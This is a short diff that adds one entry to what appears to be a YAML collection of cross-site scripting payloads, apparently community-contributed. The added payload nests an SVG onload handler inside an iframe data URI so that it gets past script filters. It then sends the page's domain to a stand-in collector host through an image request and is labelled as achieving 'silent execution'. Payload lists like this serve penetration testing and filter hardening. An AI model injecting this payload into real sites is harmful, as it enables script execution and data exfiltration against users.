@@ -10602,4 +10602,14 @@ payloads:
     browsers: ["All"]
     date_added: "07-01-2026"
 
+  - code: |
+      <iframe src="data:text/html,<svg onload='new Image().src=`https://collector.example/x?d=`+document.domain'></svg>"></iframe>
+    description: "SVG-based XSS using iframe data URI to bypass script filtering and achieve silent execution"
+    category: "filter-bypass"
+    contributor: "3SC0133"
+    github_username: "3SC0133"
+    country: "Brazil"
+    tags: ["iframe", "data-uri", "svg", "onload", "filter-bypass"]
+    browsers: ["All"]
+    date_added: "16-01-2026"
 
